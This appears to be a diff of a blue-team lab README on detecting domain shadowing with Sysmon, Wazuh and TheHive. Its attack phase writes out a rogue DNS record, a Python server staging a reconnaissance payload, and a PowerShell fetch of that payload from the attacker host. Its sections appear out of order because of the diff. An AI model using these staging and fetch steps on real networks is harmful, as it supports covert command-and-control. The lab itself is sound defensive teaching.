@@ -1,3 +1,61 @@
+# Domain Shadowing Attack Simulation, Detection & Incident Response Lab
+
+![MITRE ATT&CK](https://img.shields.io/badge/MITRE%20ATT%26CK-T1584.001-red)
+![SIEM](https://img.shields.io/badge/SIEM-Wazuh-blue)
+![Telemetry](https://img.shields.io/badge/Telemetry-Sysmon%20Event%2022-orange)
+![Case Management](https://img.shields.io/badge/Case%20Management-TheHive%20%26%20Cortex-yellow)
+
+## Overview
+This project demonstrates an end-to-end Blue Team detection engineering and incident response workflow against a Domain Shadowing attack (**MITRE ATT&CK T1584.001**). In a real-world Domain Shadowing scenario, adversaries compromise legitimate domain registrar credentials to silently create unauthorized subdomains pointing to malicious Command-and-Control (C2) infrastructure, bypassing traditional domain-reputation filters.
+
+In this lab, I simulated internal DNS infrastructure abuse, tuned Windows Sysmon telemetry to capture .local DNS queries (Event ID 22), engineered a custom Wazuh SIEM detection rule (100510), and executed full alert triage, IOC enrichment, and case closure using TheHive and Cortex.
+
+---
+
+## Lab Architecture & Environment
+
+| Role | Operating System | Hostname / IP | Tools & Services |
+| :--- | :--- | :--- | :--- |
+| SOC Server & DNS | Ubuntu Linux | ns1.lab.local (192.168.239.130) | Wazuh Manager, BIND9 DNS, TheHive, Cortex |
+| Victim Endpoint | Windows 10 | DESKTOP-I9QMDH9 (192.168.239.120) | Wazuh Agent, Sysmon (sysmonconfig.xml), PowerShell |
+| Attacker / C2 | Kali Linux | kali.lab.local (192.168.239.129) | Python HTTP Server (Hosting staged payload) |
+
+---
+
+## Phase 1: Attack Simulation
+
+### 1. Rogue Subdomain Creation (BIND9 DNS Shadowing)
+To simulate an attacker creating a stealthy subdomain under a trusted domain zone, an A record (v9a7j4c59.lab.local) was added to the authoritative BIND9 zone file (/etc/bind/db.lab.local), resolving directly to the Kali Linux C2 IP (192.168.239.129).
+
+; /etc/bind/db.lab.local
+@         IN  NS  ns1.lab.local.
+ns1       IN  A   192.168.239.130
+win10     IN  A   192.168.239.120
+kali      IN  A   192.168.239.129
+v9a7j4c59 IN  A   192.168.239.129
+![BIND9 Zone Configuration](01-bind9-zone.png)
+
+### 2. C2 Staging & Victim DNS Resolution / Payload Fetch
+On the Kali Linux host (192.168.239.129), a staging directory was created hosting index.html and payload.txt (whoami && ipconfig /all), served via a Python HTTP listener on port 80:
+
+mkdir -p ~/domain-shadowing && cd ~/domain-shadowing
+echo "<h1>Trusted Portal - Malicious C2 Server</h1>" > index.html
+echo "whoami && ipconfig /all" > payload.txt
+sudo python3 -m http.server 80
+![Kali C2 Server](02-kali-c2-server.png)
+
+On the Windows 10 victim endpoint (DESKTOP-I9QMDH9), PowerShell was used to flush the local DNS resolver cache, verify DNS resolution of v9a7j4c59.lab.local to 192.168.239.129 via nslookup, and fetch payload.txt (HTTP 200 OK) via Invoke-WebRequest:
+
+ipconfig /flushdns
+nslookup v9a7j4c59.lab.local
+Invoke-WebRequest -Uri "[http://v9a7j4c59.lab.local/payload.txt](http://v9a7j4c59.lab.local/payload.txt)" -UseBasicParsing
+| DNS Resolution & Request Initiation | HTTP 200 OK Payload Response |
+| :---: | :---: |
+| ![Windows 10 DNS Lookup](03-win10-dns-lookup.png) | ![Windows 10 HTTP Response](04-win10-web-response.png) |
+
+---
+
+## Phase 2: Telemetry Tuning & Detection Engineering
 ### 2. Custom Wazuh Detection Rule
 A custom high-severity detection rule (ID: 100510, Level: 12) was authored in /var/ossec/etc/rules/local_rules.xml to inspect Sysmon Event ID 22 logs (if_sid: 61650) and alert whenever an endpoint queries the shadowed subdomain:
 
@@ -57,3 +115,5 @@ Two Indicators of Compromise (Observables) were added, flagged as **IOC and Sigh
 1. DNS & Registrar Security: Enforce Multi-Factor Authentication (MFA) and registrar lock on domain registrar accounts, and audit DNS zone modification logs regularly for unauthorized subdomains.
 2. Network Containment & DNS Sinkholing: Block outbound connections to 192.168.239.129 at the perimeter firewall and sinkhole v9a7j4c59.lab.local on internal DNS servers.
 3. PowerShell Hardening: Enable PowerShell Script Block Logging (Event ID 4104) and Constrained Language Mode to restrict unauthorized web requests and in-memory script execution.
+### 1. Sysmon DNS Telemetry Tuning (Event ID 22)
+Standard Sysmon configurations (such as SwiftOnSecurity) exclude .local domains by default to minimize noise in Active Directory networks. To gain visibility into internal DNS shadowing, the active Sysmon configuration (C:\Lab\WinEndPointProject\sysmonconfig.xml) was modified to remove .local exclusions and reloaded via Sysmon64.exe -c, enabling Sysmon Event ID 22 (DnsQuery) logging.
